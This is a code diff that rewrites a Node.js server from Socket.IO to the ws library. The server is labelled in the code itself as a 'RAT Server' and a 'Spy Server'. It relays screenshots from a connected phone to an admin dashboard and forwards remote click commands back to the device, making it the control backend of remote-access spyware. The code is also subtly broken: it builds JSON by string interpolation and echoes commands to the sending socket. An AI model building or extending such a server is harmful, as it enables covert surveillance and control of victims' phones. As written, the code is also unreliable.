@@ -1,42 +1,32 @@
+// server.js (Node.js + Express + ws)
+const express = require('express');
 const http = require('http');
-const socketIo = require('socket.io');
-const path = require('path');
+const { WebSocketServer } = require('ws');
 
-// Create an HTTP server
-const server = http.createServer();
+const app = express();
+const server = http.createServer(app);
+const wss = new WebSocketServer({ server });
 
-// Attach Socket.io to the server
-const io = socketIo(server);
-
-// IMPORTANT: Serve the Socket.IO client library so the Android app can load it
-server.on('request', (req, res) => {
-    if (req.url === '/socket.io/socket.io.js') {
-        res.sendFile(path.join(__dirname, 'node_modules', 'socket.io-client', 'dist', 'socket.io.js'));
-    } else {
-        // If it's not the client library, send a simple response
-        res.writeHead(200);
-        res.end('RAT Server is Running');
-    }
-});
-
-io.on('connection', (socket) => {
-    console.log('User connected:', socket.id);
-
-    socket.on('control-command', (data) => {
-        // Send command to the specific phone
-        io.to(socket.id).emit('execute-command', data);
-    });
-
-    socket.on('screen-data', (data) => {
-        console.log('Phone screen update:', data);
-    });
+wss.on('connection', (ws) => {
+    console.log('Device connected');
     
-    socket.on('disconnect', () => {
-        console.log('User disconnected:', socket.id);
+    ws.on('message', (message) => {
+        const msg = JSON.parse(message);
+        if(msg.type === 'screenshot') {
+            // Broadcast to admin dashboard
+            broadcast(`{"type":"img","data":"${msg.data}"}`);
+        }
+        if(msg.command) {
+            // Forward clicks back to device
+            ws.send(JSON.stringify({ command: msg.command }));
+        }
     });
 });
 
-const PORT = process.env.PORT || 3000;
-server.listen(PORT, () => {
-    console.log(`Server running on port ${PORT}`);
-});
+function broadcast(data) {
+    wss.clients.forEach(client => {
+        if (client.readyState === 1) client.send(data);
+    });
+}
+
+server.listen(3000, () => console.log('Spy Server Running'));
